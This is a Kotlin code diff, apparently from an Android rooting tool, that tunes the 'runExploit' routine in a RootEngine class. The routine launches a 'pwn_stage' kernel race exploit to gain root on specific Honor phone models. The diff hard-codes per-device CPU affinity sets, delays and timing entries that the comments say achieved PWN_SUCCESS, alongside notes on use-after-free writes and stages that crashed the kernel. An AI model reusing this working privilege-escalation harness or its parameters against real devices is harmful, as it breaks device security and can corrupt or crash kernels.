@@ -971,12 +971,12 @@ object RootEngine {
         )
     }
 
-    /** 竞态模式：快速模式只轮转已验证成功组合的全部时序；全量模式扫描所有组合。 */
+    /** 竞态模式：快速模式只跑各机型实机验证成功的固定组合；全量模式扫描所有组合。 */
     enum class RaceMode { FAST, FULL_SCAN }
 
     /** 执行提权：后台 setsid 启动 pwn_stage，轮询结果。
-     *  FAST：按机型把已验证成功组合排前（荣耀100/200/90GT 各自优先），每组跑满 8 组 lead/qlag；
-     *        未命中再退回全量扫描，避免成功组合因时序错过后长期漂在后面组合。
+     *  FAST：按机型只跑写死的实机成功 CPU+delay 组合，每组跑满 8 组 lead/qlag；
+     *        任一组命中即结束，全部未命中直接失败，不再自动切全量。
      *  FULL_SCAN：原有自动扫描模式，遍历所有 CPU 组合 + 时序。 */
     fun runExploit(onProgress: (String) -> Unit, mode: RaceMode = RaceMode.FULL_SCAN): Result<Unit> = runCatching {
         fun killPwn() {
@@ -1164,135 +1164,64 @@ object RootEngine {
         }
 
         if (mode == RaceMode.FAST) {
-            fun profile(cpus: String, delays: String, note: String): Pair<String, String> =
-                "env REBIRTH_CPUS=$cpus REBIRTH_DELAYS=$delays REBIRTH_TIMING=1 REBIRTH_PASSES=8 " to note
+            // 单个固定 delay + 8 pass 时序轮转：timing_table 的 8 组 lead/qlag
+            // 各跑一遍，既覆盖实机成功时序，也不再跑邻域猜测值。
+            fun fixed(cpus: String, delay: Int, note: String): Pair<String, String> =
+                "env REBIRTH_CPUS=$cpus REBIRTH_DELAYS=$delay REBIRTH_TIMING=1 REBIRTH_PASSES=8 " to note
 
-            // 荣耀200（ELI-AN00）：{3,4,6,5} 是主要命中组合（52/64 都成功过）；
-            // {0,5,6,4} 常过门限/post 但 root=0。延迟用奇数个邻域（3/5 个）：
-            // pwn_stage 的 timing 索引 = total_attempt % 8，奇数个 delay 时 8 个 pass
-            // 能让每个 delay 都轮遍全部 8 组 lead/qlag 时序，覆盖抖动。
-            // 【2026-12-20 实机成功】crow 平台（MAA/ELI，均 5.15.194-gd1cdcc28f0f7）
-            // 18:24 MAA 全量扫描里 PWN_SUCCESS 的参数是 old=0 morph=7 v=5 q=4 +
-            // delay=160 + lead=5000/qlag=0（timing_table[4]）。该组合原本不在任何 FAST
-            // profile 里，导致每次都要空跑到全量（耗时 4 分钟）。现在提到首位直击成功点。
-            // delay 用 144/160/176：timing=total_attempt%8，pass=1 时 delay=160 恰好取到
-            // timing[4]={5000,0}，即成功参数；邻域 144/176 覆盖调度抖动。
-            val crowWin = profile("0,7,5,4", "144,160,176", "crow {0,7,5,4} delay=144/160/176 (MAA 160+5000 成功点)")
-            val p200 = listOf(
-                crowWin,
-                profile("3,4,6,5", "52,56,60,64,68", "荣耀200 {3,4,6,5} delay=52/56/60/64/68"),
-                profile("0,5,6,4", "76,80,84,108,112", "荣耀200 {0,5,6,4} delay=76/80/84/108/112"),
-                profile("2,3,6,4", "84,88,92", "荣耀200 {2,3,6,4} delay=84/88/92")
+            // 90GT/MAG-AN00/PGT-AN00（kalama，5.15.194 gd1cdcc28f0f7）：
+            // 实机 PWN_SUCCESS 全部落在 {2,3,6,4}：
+            // 21:58 delay=136 lead=0/qlag=2000；12:57 delay=84 lead=2000/qlag=0；
+            // 22:10 delay=56 lead=2000/qlag=0；22:53 delay=104 lead=1000/qlag=1000。
+            val pKalama = listOf(
+                fixed("2,3,6,4", 136, "kalama {2,3,6,4} delay=136（21:58 成功）"),
+                fixed("2,3,6,4", 56, "kalama {2,3,6,4} delay=56（PGT 22:10 成功）"),
+                fixed("2,3,6,4", 84, "kalama {2,3,6,4} delay=84（12:57 成功）"),
+                fixed("2,3,6,4", 104, "kalama {2,3,6,4} delay=104（PGT 22:53 成功）")
             )
-            // 荣耀100（MAA-AN00）：已验证成功组合，之前快扫没有覆盖，导致空跑到全量。
-            val p100 = listOf(
-                crowWin,
-                profile("1,5,4,6", "80,84,88", "荣耀100 {1,5,4,6} delay=80/84/88")
+            // 荣耀 Magic5/MAA-AN00（crow，5.15.180 g8a5665422aad）：
+            // 实机 PWN_SUCCESS 参数是 {0,7,5,4} delay=160 lead=5000/qlag=0。
+            val pCrow = listOf(
+                fixed("0,7,5,4", 160, "crow {0,7,5,4} delay=160（MAA 成功点）")
             )
-            // 90GT/PGT-AN10（kalama，8 Gen2）：{2,3,6,4} delay=84 是本机实测成功点
-            // （12:57 全量扫描 attempt=51 stage=2 → PWN_SUCCESS，仅 15 秒命中）。
-            // 【2026-12-20 关键修复】delay 必须是奇数个！pwn_stage 里
-            //   total_attempt = pwn_pass * delay_count + attempt_index;
-            //   ti = total_attempt % 8; lead/qlag = timing_table[ti]
-            // delay_count=2（偶数）时，delay=84（index 0）只能配到 ti=0/2/4/6，
-            // delay=88（index 1）只能配到 ti=1/3/5/7。而 12:57 成功点的真实参数是
-            // delay=84 + lead=2000/qlag=0（ti=3）——偶数 delay 配奇数 ti，
-            // 在当前 FAST 里根本不会被跑到，所以每次都空跑到全量才命中。
-            // 改成 3 个 delay（奇数）后，每个 delay 都能轮遍全部 8 组 lead/qlag，
-            // 成功点 delay=84 + ti=3 在 pass=1 即被覆盖。
-            // 【2026-12-21 11:24 实机】全量扫描 attempt=70 delay=72（old=1 morph=3 v=6 q=4,
-            // lead=1000/qlag=1000=ti6）STEP_ROOT stage=1 + STAGEA_READY 全部拿到，是本机
-            // 最新、最可靠的 Stage A 命中点。10:55 的 delay=84 也是同一组合命中。把两者
-            // 合并成一组（奇数 3 个 delay，8 pass 内每个都轮遍全部 8 组 lead/qlag）放首位。
-            // 【刻意不加 delay=144】11:24 的 Stage B 是 attempt=75 delay=144 命中的，但写
-            // 落点不对导致内核崩溃重启（STEP_ROOT stage=2 后连 STEPBINFO 都没打出）。加进
-            // FAST 只会更快触发重启，收益为负——Stage B 命中是随机的，交给 payload 自己。
-            val p90 = listOf(
-                profile("1,3,6,4", "72,84,88", "90GT {1,3,6,4} delay=72/84/88 (本机 11:24 + 10:55 Stage A 命中点)"),
-                profile("2,3,6,4", "84,88,92", "90GT {2,3,6,4} delay=84/88/92 (本机 12:57 成功点 84+lead2000)"),
-                // 【2026-12-20 21:58 实机】FAST 未命中，全量扫描 attempt=34 delay=136
-                // （old=2 morph=3 v=6 q=4, lead=0/qlag=2000）直接 PWN_SUCCESS。
-                profile("2,3,6,4", "136", "90GT {2,3,6,4} delay=136 (本机 21:58 全量成功点)")
+            // 荣耀200/ELI-AN00（crow，5.15.180 e5d92b9375d9）：
+            // Stage A 命中 {2,3,6,4} delay=72 lead=1000/qlag=1000；
+            // 随后 Stage B 在 {0,5,6,4} delay=44 完成。两组都保留为固定组合。
+            val pEli = listOf(
+                fixed("2,3,6,4", 72, "ELI {2,3,6,4} delay=72（10:14 Stage A 命中）"),
+                fixed("0,5,6,4", 44, "ELI {0,5,6,4} delay=44（10:15 Stage B 命中）")
             )
-            // 【2026-12-21 PGT-AN10 08:01 日志】全量扫描 attempt=44 首次跑通 Stage A：
-            // old=0 morph=5 v=6 q=4 + delay=56 + lead=5000/qlag=0（RACEPOST root=1，
-            // STAGEA_READY cred/sqes/slide 全拿到）。该组合此前不在任何 FAST profile 里，
-            // 每次都要空跑到全量才碰到。把 56 的邻域放到 PGT 首位，5 个 delay（奇数）
-            // 保证 8 个 pass 内每个 delay 都轮遍全部 8 组 lead/qlag。
-            val pgt = listOf(
-                profile("0,5,6,4", "52,56,60,64,68", "PGT-AN10 {0,5,6,4} delay=52/56/60/64/68 (08:01 Stage A 命中 56+lead5000)"),
-                profile("2,3,6,4", "84,88,92", "90GT {2,3,6,4} delay=84/88/92 (12:57 成功点)")
+            // 荣耀300/AMM-AN00（5.15.194 gef70c8ac1ab0，专属 pwn_stage_amm）：
+            // 09:49 实机 PWN_SUCCESS 出现在 {3,4,6,5} delay=80 lead=0/qlag=2000。
+            val pAmm = listOf(
+                fixed("3,4,6,5", 80, "荣耀300 {3,4,6,5} delay=80（09:49 成功点）")
             )
-            // 荣耀300（AMM-AN00）：5.15.194 但构建串 gef70c8ac1ab0，已用其 boot.img 重标
-            // 15 个符号地址与全部 BTF 结构偏移，专属 payload=pwn_stage_amm。暂无实机命中
-            // 样本，先用同主版本已验证的 90GT / crow / 200 组合各一组，未命中即进全量。
-            // 09:32 实机日志：{3,4,6,5} 门限最好（pi1=8/40，delay 56/60/64 均 pooo=1），
-            // 90GT {2,3,6,4} 次之（pi1=5/24），crow {0,7,5,4} 最差（pi1=0，qe=ve=99）。
-            // 按实测门限排序，去掉 crow 组。
-            // 【2026-12-21 09:49 实机 PWN_SUCCESS】同机型全量扫描在 {3,4,6,5} 上命中，
-            // 成功前最后的 STEP 是 delay=80 lead=0 qlag=2000；把该高延迟邻域也加进 FAST，
-            // 下次尽量在 75s 内直接命中，不必再跑 4 分钟全量。
-            val p300 = listOf(
-                profile("3,4,6,5", "52,56,60,64,68", "荣耀300 {3,4,6,5} delay=52/56/60/64/68 (09:32 门限最佳)"),
-                profile("3,4,6,5", "68,76,80,84,96", "荣耀300 {3,4,6,5} delay=68/76/80/84/96 (09:49 成功邻域)"),
-                profile("2,3,6,4", "84,88,92", "荣耀300 {2,3,6,4} delay=84/88/92"),
-                profile("0,5,6,4", "52,56,60,64,68", "荣耀300 {0,5,6,4} delay=52/56/60/64/68")
-            )
-            // 5.10（ALI-AN00/parrot，骁龙 6 Gen 1 = 4×A78@2.2G + 4×A55@1.8G，
-            // cpu0-3 小核 / cpu4-7 大核，无超大核）：143204 竞态从未命中过，
-            // 但 16:37 全量日志里 combo 23 {2,3,4,7} + delay=52 + qlag=2000 曾到
-            // pooo=1（UAF 写生效，仅 last-mile rmem 未清零）。
-            // 竞态要求 v/q 同 cluster 低延迟同步 → v/q 放 A78 大核(4-7)，
-            // old/morph 放 A55 小核制造窗口。最接近命中的组合排首位，再补一组
-            // v/q 相邻大核（6,5）样本，最后跟 5.15 已验证的通用组合。
-            // 【2026-12-20 关键进展】16:37 日志里唯一一次 pooo=1（UAF 写生效，
-            // rmem=1344/bl=0，门限 pi=1 conn=1 ooo=1 lbv=1 全过）的参数是
-            // old=0 morph=7 v=5 q=4 + delay=144 + lead=2000/qlag=0。但该组合既不在
-            // 原 FAST profile、也不在全量扫描表里，等于每次都绕开了唯一命中点。
-            // 现把它提到首位，delay 聚焦 136/144/160 高延迟邻域（timing 8 组轮转
-            // 含 {2000,0}，一定能覆盖 lead=2000/qlag=0），优先复现这个半命中。
+            // 5.10/ALI-AN00（parrot）：目前只有 16:37 半命中（pooo=1，rmem 未清零），
+            // 尚无 PWN_SUCCESS 样本；用该半命中点作为固定组合。
             val p510 = listOf(
-                profile("0,7,5,4", "136,144,160", "5.10 {0,7,5,4} delay=136/144/160 (16:37 pooo=1 命中点)"),
-                profile("2,3,4,7", "48,52,56,60,64", "5.10 {2,3,4,7} delay=48/52/56/60/64"),
-                profile("2,3,6,5", "48,52,56,60,64", "5.10 {2,3,6,5} delay=48/52/56/60/64"),
-                profile("0,5,6,4", "52,56,60,64,68", "5.10 {0,5,6,4} delay=52/56/60/64/68"),
-                profile("3,4,6,5", "52,56,60,64,68", "5.10 {3,4,6,5} delay=52/56/60/64/68")
+                fixed("0,7,5,4", 144, "5.10 {0,7,5,4} delay=144（16:37 唯一半命中）")
             )
             val info = deviceInfo()
             val board = try { android.os.Build.BOARD } catch (_: Throwable) { "" }
-            // 【2026-12-20 按用户要求改为「严格只跑本机」】
-            // 旧版每个机型都把其它机型的列表拼在后面兜底（如 kalama = p90+p200+p100），
-            // 导致 MAG-AN00 跑 7 组、其中 crow(MAA/ELI 专用)重复两次，既慢又无效。
-            // 现在每台设备只跑自己已验证成功的组合；不命中就快速进全量扫描兜底。
+            // 只跑本机已写死的固定成功组合；未知机型借用验证次数最多的 kalama 组合。
             val known = when {
                 info.model == "ALI-AN00" || board == "parrot" -> p510
-                info.model == "MAA-AN00" -> p100
-                info.model == "ELI-AN00" -> p200
-                info.model == "PGT-AN10" -> pgt
-                info.model == "AMM-AN00" -> p300
-                info.model == "MAG-AN00" || board == "kalama" -> p90
-                // 未知机型没有专属已验证组合，用最通用的 90GT/200 各一组快速试，
-                // 仍不命中就进全量，避免拼一长串别人的列表。
-                else -> listOf(
-                    profile("0,5,6,4", "80", "通用 {0,5,6,4} delay=80"),
-                    profile("2,3,6,4", "88", "通用 {2,3,6,4} delay=88")
-                )
+                info.model == "MAA-AN00" -> pCrow
+                info.model == "ELI-AN00" -> pEli
+                info.model == "AMM-AN00" -> pAmm
+                info.model == "MAG-AN00" || info.model == "PGT-AN00" ||
+                    info.model == "PGT-AN10" || board == "kalama" -> pKalama
+                else -> pKalama.take(2)
             }
             val fastProfiles = known.mapIndexed { i, (env, note) ->
                 env to "快速模式 ${i + 1}/${known.size}：$note，轮转 8 组时序…"
             }
             for ((env, label) in fastProfiles) {
-                // 竞态成功靠窗口命中而非耗时：90GT 本机 21:58 全量 5 秒、MAA 24 秒、
-                // ELI 37 秒均命中，超时上限从没成为瓶颈。保持 75s/45s 及时止损。
+                // 固定组合的 8 个 pass 通常 30 秒内跑完，75s/45s 只作及时止损。
                 if (runStage(env, label, 75_000L, 45_000L, fatalOnMiss = false)) return@runCatching
             }
-            onProgress("快速模式未命中，切换全量扫描…")
-            // 【2026-12-21 回滚】曾尝试放宽到 10min/120s，但三份成功日志证明成功率与
-            // 超时无关（唯一接近上限的 AMM 也只 3分23秒，在 4 分钟内）。11:24 重启是
-            // Stage B 半命中写坏内核，看门狗管不到；放宽只会让失败多等 6 分钟。恢复 4min/20s。
-            runStage(
-                "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ",
-                "全量扫描：自动适配 CPU 组合…", 4 * 60 * 1000L, 20_000L, fatalOnMiss = true
+            throw IllegalStateException(
+                "快速模式已跑完本机固定成功组合，未命中；如需全量扫描，请关闭快速模式后重试"
             )
         } else {
             runStage(
